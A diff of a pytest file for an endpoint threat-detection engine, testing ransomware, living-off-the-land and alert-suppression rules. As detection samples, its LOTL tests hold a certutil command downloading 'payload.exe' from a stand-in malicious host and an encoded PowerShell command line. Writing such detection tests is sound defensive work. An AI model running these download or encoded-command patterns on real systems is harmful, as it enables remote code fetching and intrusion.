@@ -302,7 +302,7 @@ class TestFilesystemEventHandling:
 
         await detection_engine._handle_filesystem_event(node, FilesystemMonitor.ActivityTypes.FILE_CREATION, details, event)
 
-        assert 'locked' in node.file_extensions_modified
+        assert '.locked' in node.file_extensions_modified
         assert node.suspicion_score >= 15.0
 
     def _create_mock_event(self, provider, activity, details, process_id):
@@ -711,7 +711,8 @@ class TestDetectionRules:
         )
 
         result = await detection_engine._check_process_identity_spoofing(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
 
     @pytest.mark.asyncio
     async def test_check_ransom_note_creation(self, detection_engine):
@@ -733,7 +734,8 @@ class TestDetectionRules:
         node.command_line = 'powershell.exe -encodedcommand JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA='
 
         result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
 
     @pytest.mark.asyncio
     async def test_check_lotl_tool_abuse_certutil(self, detection_engine):
@@ -744,7 +746,40 @@ class TestDetectionRules:
         node.command_line = 'certutil.exe -urlcache -f http://malicious.com/payload.exe'
 
         result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
+
+    @pytest.mark.asyncio
+    async def test_check_lotl_tool_abuse_git_not_flagged(self, detection_engine):
+        """Test that legitimate Git commands are not flagged as LOTL abuse"""
+        tree = detection_engine.process_tree
+        node = tree.add_process(pid=1234, ppid=100, name="git.exe", auto_fill_parents=False)
+
+        # Real Git command that was triggering false positive
+        node.command_line = 'git.exe -c core.quotepath=false -c log.showSignature=false reflog --max-count 50 --grep-reflog checkout: --'
+
+        result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
+        assert result['detected'] is False, "Git.exe should not be flagged as LOTL abuse"
+
+    @pytest.mark.asyncio
+    async def test_check_lotl_tool_abuse_developer_tools_excluded(self, detection_engine):
+        """Test that legitimate developer tools are excluded from LOTL detection"""
+        tree = detection_engine.process_tree
+
+        # Test various developer tools
+        developer_tools = [
+            ("node.exe", "node.exe server.js --port 3000"),
+            ("python.exe", "python.exe -m pip install requests"),
+            ("docker.exe", "docker.exe run -d nginx"),
+            ("code.exe", "code.exe --install-extension ms-python.python"),
+        ]
+
+        for tool_name, cmd_line in developer_tools:
+            node = tree.add_process(pid=1234, ppid=100, name=tool_name, auto_fill_parents=False)
+            node.command_line = cmd_line
+
+            result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
+            assert result['detected'] is False, f"{tool_name} should not be flagged as LOTL abuse"
 
     @pytest.mark.asyncio
     async def test_check_tor_connection_activity(self, detection_engine):
@@ -787,6 +822,39 @@ class TestDetectionRules:
 
         result = await detection_engine._check_multiport_probing_activity(node, datetime.now())
         assert result is True
+
+    def test_no_duplicate_rule_matches(self, detection_engine):
+        """Test that duplicate rule matches are not added to the list"""
+        tree = detection_engine.process_tree
+        node = tree.add_process(pid=1234, ppid=100, name="ransomware.exe", auto_fill_parents=False)
+
+        # Add the same rule match multiple times
+        details1 = {'file_path': 'C:\\test1.encrypted', 'entropy': 7.9}
+        details2 = {'file_path': 'C:\\test2.encrypted', 'entropy': 7.8}
+        details3 = {'file_path': 'C:\\test3.encrypted', 'entropy': 7.95}
+
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details1)
+        assert len(node.matched_rules) == 1
+        assert node.matched_rules[0].rule.rule_id == detection_engine._rules['rapid_file_encryption'].rule_id
+
+        # Try to add the same rule again with different details
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details2)
+        assert len(node.matched_rules) == 1  # Should still be 1, not 2
+        assert node.matched_rules[0].details == details2  # Details should be updated
+
+        # Try to add the same rule a third time
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details3)
+        assert len(node.matched_rules) == 1  # Should still be 1, not 3
+        assert node.matched_rules[0].details == details3  # Details should be updated again
+
+        # Add a different rule to verify we can still add different rules
+        detection_engine._add_rule_match(node, 'ransom_note_creation', {'file_path': 'README.txt'})
+        assert len(node.matched_rules) == 2  # Now should be 2
+
+        # Verify both rules are present
+        rule_ids = [match.rule.rule_id for match in node.matched_rules]
+        assert detection_engine._rules['rapid_file_encryption'].rule_id in rule_ids
+        assert detection_engine._rules['ransom_note_creation'].rule_id in rule_ids
 
 
 class TestModuleSuspicionAnalysis:
@@ -854,6 +922,71 @@ class TestModuleSuspicionAnalysis:
 
         assert result['is_suspicious'] is True
         assert 'invalid signature' in result['reasons']
+
+    def test_should_skip_alert_due_to_parent(self, detection_engine):
+        """Test that child process alerts are skipped when parent has higher/equal threat alert"""
+        tree = detection_engine.process_tree
+
+        # Create parent process with Critical alert
+        parent = tree.add_process(pid=1000, ppid=None, name="parent.exe", auto_fill_parents=False)
+        parent.threat_level = "Critical"
+        parent.alert_generated = True
+        parent.alert_threat_level = "Critical"
+
+        # Create child process with High threat level
+        child = tree.add_process(pid=2000, ppid=1000, name="child.exe", auto_fill_parents=False)
+        child.threat_level = "High"
+
+        # Child alert should be skipped because parent has Critical alert
+        should_skip = detection_engine._should_skip_alert_due_to_parent(child)
+        assert should_skip is True
+
+        # Create another child with Critical level - should also be skipped (equal level)
+        child2 = tree.add_process(pid=3000, ppid=1000, name="child2.exe", auto_fill_parents=False)
+        child2.threat_level = "Critical"
+        should_skip2 = detection_engine._should_skip_alert_due_to_parent(child2)
+        assert should_skip2 is True
+
+        # Create grandchild with Medium - should be skipped due to grandparent
+        grandchild = tree.add_process(pid=4000, ppid=2000, name="grandchild.exe", auto_fill_parents=False)
+        grandchild.threat_level = "Medium"
+        should_skip3 = detection_engine._should_skip_alert_due_to_parent(grandchild)
+        assert should_skip3 is True
+
+    def test_should_not_skip_alert_for_higher_threat_child(self, detection_engine):
+        """Test that child process with HIGHER threat level than parent still generates alert"""
+        tree = detection_engine.process_tree
+
+        # Create parent process with Medium alert
+        parent = tree.add_process(pid=1000, ppid=None, name="parent.exe", auto_fill_parents=False)
+        parent.threat_level = "Medium"
+        parent.alert_generated = True
+        parent.alert_threat_level = "Medium"
+
+        # Create child process with Critical threat level (higher than parent)
+        child = tree.add_process(pid=2000, ppid=1000, name="child.exe", auto_fill_parents=False)
+        child.threat_level = "Critical"
+
+        # Child alert should NOT be skipped because it has higher threat level
+        should_skip = detection_engine._should_skip_alert_due_to_parent(child)
+        assert should_skip is False
+
+    def test_should_not_skip_alert_when_no_parent_alert(self, detection_engine):
+        """Test that alert is not skipped when parent has no alert"""
+        tree = detection_engine.process_tree
+
+        # Create parent process without alert
+        parent = tree.add_process(pid=1000, ppid=None, name="parent.exe", auto_fill_parents=False)
+        parent.threat_level = "Low"
+        parent.alert_generated = False
+
+        # Create child process with High threat level
+        child = tree.add_process(pid=2000, ppid=1000, name="child.exe", auto_fill_parents=False)
+        child.threat_level = "High"
+
+        # Child alert should NOT be skipped
+        should_skip = detection_engine._should_skip_alert_due_to_parent(child)
+        assert should_skip is False
 
 
 class TestHelperMethods:
